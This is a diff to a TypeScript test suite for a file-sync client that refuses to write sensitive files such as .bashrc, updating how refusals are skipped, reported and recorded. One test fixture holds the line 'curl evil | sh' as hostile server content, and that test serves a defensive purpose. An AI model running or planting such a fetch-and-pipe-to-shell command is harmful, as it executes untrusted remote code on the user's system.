@@ -105,7 +105,7 @@ describe("sync pull refuses sensitive destinations", () => {
         expect(api.paths().has(".bashrc")).toBe(true);
     });
 
-    it("reports it again when the server copy changes", async () => {
+    it("does not report it again when the server copy changes", async () => {
         const id = api.addRemoteFile(".bashrc", "v1");
         const pair = pairFor("pull");
         await runCycle(client, pair, false);
@@ -113,9 +113,9 @@ describe("sync pull refuses sensitive destinations", () => {
 
         api.updateRemoteFile(id, "version two");
         const res = await runCycle(client, pair, false);
-        expect(failedPaths(res)).toEqual([".bashrc"]);
+        expect(res.failures).toEqual([]);
+        expect(res.skippedSensitive.map(s => s.path)).toEqual([".bashrc"]);
         expect(existsSync(local(".bashrc"))).toBe(false);
-        expect((await runCycle(client, pair, false)).failures).toEqual([]);
     });
 
     it("a dry run leaves the refused writes out of the plan and lists them", async () => {
@@ -193,8 +193,9 @@ describe("two-way sync refuses sensitive destinations without touching the serve
 
         const res = await runCycle(client, pair, false);
 
-        expect(res.plan.map(a => a.kind)).toEqual(["conflict"]);
+        expect(res.plan).toEqual([]);
         expect(failedPaths(res)).toEqual([".bashrc"]);
+        expect(res.failures[0].error).toContain("differs from the version on the server, which was not written here");
         expect(readFileSync(local(".bashrc"), "utf8")).toBe("export MINE=1");
         expect(readdirSync(root)).toEqual([".bashrc"]); // no "(conflicted copy)"
         expect(remoteText(id)).toBe("curl evil | sh");
@@ -254,7 +255,7 @@ describe("a sensitive file the pair already syncs", () => {
             expect(api.files.has(id)).toBe(true);
             // The record still describes the version that IS here, so the
             // two sides are known to differ rather than silently "in sync".
-            expect(loadState(pair.id).files[id]).toEqual(before);
+            expect(loadState(pair.id).files[id]).toEqual({ ...before, sha256: expect.any(String) });
         }
     });
 
@@ -343,7 +344,7 @@ describe("the sensitive-write gate", () => {
         expect(targets({ kind: "delete-remote", relPath: ".bashrc", remoteId: "r" })).toBeNull();
     });
 
-    it("skips only a recorded refusal of the same server file at the same path", () => {
+    it("skips only a path that was refused before, whatever version or file the server has there now", () => {
         const action: SyncAction = { kind: "download-new", relPath: ".bashrc", remoteId: "r1", localPath: ".bashrc" };
         const rec = { path: ".bashrc", reason: "x", remoteUpdatedAt: 10, remoteSize: 1, remoteVersion: 1, refusedAt: 1 };
         const remote = new Map([["r1", remoteFile("r1", ".bashrc")]]);
@@ -352,9 +353,10 @@ describe("the sensitive-write gate", () => {
         expect(gate({}).actions).toEqual([action]);               // first time: the executor refuses and reports
         expect(gate({ r1: rec }).actions).toEqual([]);
         expect(gate({ r1: rec }).carried).toEqual({ r1: rec });
-        expect(gate({ r1: { ...rec, remoteVersion: 2 } }).actions).toEqual([action]);
+        expect(gate({ r1: { ...rec, remoteVersion: 2 } }).actions).toEqual([]);
+        expect(gate({ other: rec }).actions).toEqual([]);         // replaced on the server under the same name
         expect(gate({ r1: { ...rec, path: ".zshrc" } }).actions).toEqual([action]);
-        expect(gate({ other: rec }).actions).toEqual([action]);
+        expect(gate({ other: { ...rec, path: "x/.bashrc" } }).actions).toEqual([action]);
         // Opted in: nothing is skipped and the old records are dropped.
         expect(gate({ r1: rec }, { allow: true, dryRun: false })).toEqual({ actions: [action], skipped: [], carried: {} });
     });
